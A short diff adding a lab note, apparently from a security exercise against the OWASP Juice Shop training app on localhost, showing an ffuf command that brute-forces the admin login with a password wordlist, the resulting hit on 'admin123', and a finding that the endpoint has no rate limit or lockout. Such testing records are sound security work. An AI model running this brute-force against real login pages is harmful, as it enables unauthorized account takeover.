@@ -1,0 +1,10 @@
+# A07 Authentication Failures  --  login brute force  (tool: ffuf)
+
+$ ffuf -u http://localhost:3000/rest/user/login -X POST -H 'Content-Type: application/json' \
+       -d '{"email":"admin@juice-sh.op","password":"FUZZ"}' -w passwords.txt -mc 200 -v
+
+[Status: 200, Size: 784, Words: 1, Lines: 1, Duration: 120ms]
+| URL | http://localhost:3000/rest/user/login
+    * FUZZ: admin123
+
+=> only "admin123" returns HTTP 200 + token; the other 8 return 401. No rate-limit, no lockout.
